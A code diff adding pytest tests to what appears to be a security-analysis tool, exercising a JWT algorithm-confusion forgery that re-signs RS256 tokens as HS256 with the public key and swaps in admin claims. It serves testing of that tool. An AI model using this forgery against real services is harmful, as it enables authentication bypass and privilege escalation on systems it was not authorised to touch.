@@ -176,3 +176,63 @@ def test_saml_get_binding_flag():
 def test_saml_non_saml_input():
     r = ac.analyze_saml("<html>not saml</html>")
     assert any(i["id"] == "saml-not-saml" for i in r["issues"])
+
+
+# --------------------------------------------------------------------------- JWT: alg-confusion (RS/ES -> HS)
+def _make_rs256(payload: dict) -> str:
+    # the original RSA signature is irrelevant to the forge (it is discarded and re-signed), so a placeholder
+    # third segment is fine for exercising the confusion forgery.
+    header = {"alg": "RS256", "typ": "JWT"}
+    h = _b64(json.dumps(header, separators=(",", ":")).encode())
+    p = _b64(json.dumps(payload, separators=(",", ":")).encode())
+    return f"{h}.{p}.{_b64(b'placeholder-rsa-signature')}"
+
+
+_PUBKEY = ("-----BEGIN PUBLIC KEY-----\n"
+           "MFwwDQYJKoZIhvcNAQEBBQADSwAwSAJBAKexamplepublickeymaterialforthetest==\n"
+           "-----END PUBLIC KEY-----\n")
+
+
+def test_alg_confusion_forges_hs_signed_with_public_key():
+    tok = _make_rs256({"sub": "guest", "admin": False})
+    forged = ac.forge_alg_confusion(tok, {"sub": "admin", "admin": True}, _PUBKEY)
+    d = ac.decode_jwt(forged)
+    assert d["header"]["alg"] == "HS256"          # switched to HMAC
+    assert d["payload"]["admin"] is True          # attacker-chosen claims
+    # a server that HMAC-verifies with the public-key bytes it published accepts the forged token
+    want = hmac.new(_PUBKEY.encode(), d["signing_input"].encode(), hashlib.sha256).digest()
+    assert ac._b64url_decode(d["signature_b64"]) == want
+
+
+def test_alg_confusion_defaults_to_original_claims():
+    tok = _make_rs256({"sub": "guest", "role": "user"})
+    d = ac.decode_jwt(ac.forge_alg_confusion(tok, None, _PUBKEY))
+    assert d["payload"] == {"sub": "guest", "role": "user"}
+
+
+def test_alg_confusion_rejects_non_asymmetric_token():
+    hs = _make_hs256({"sub": "1"}, "secret")
+    try:
+        ac.forge_alg_confusion(hs, {"x": 1}, _PUBKEY)
+        assert False, "expected ValueError for a non-asymmetric token"
+    except ValueError:
+        pass
+
+
+def test_alg_confusion_rejects_bad_target_alg():
+    tok = _make_rs256({"sub": "1"})
+    try:
+        ac.forge_alg_confusion(tok, {"x": 1}, _PUBKEY, alg="none")
+        assert False, "expected ValueError for a non-HS target alg"
+    except ValueError:
+        pass
+
+
+def test_alg_confusion_variants_are_distinct_and_valid():
+    tok = _make_rs256({"sub": "guest"})
+    variants = ac.alg_confusion_variants(tok, {"admin": True}, _PUBKEY)
+    labels = [lbl for lbl, _ in variants]
+    assert len(set(labels)) == len(labels)        # no duplicate labels
+    assert len({t for _, t in variants}) == len(variants)  # each key encoding yields a distinct signature
+    for _lbl, t in variants:                       # every variant is a well-formed HS256 token
+        assert ac.decode_jwt(t)["header"]["alg"] == "HS256"
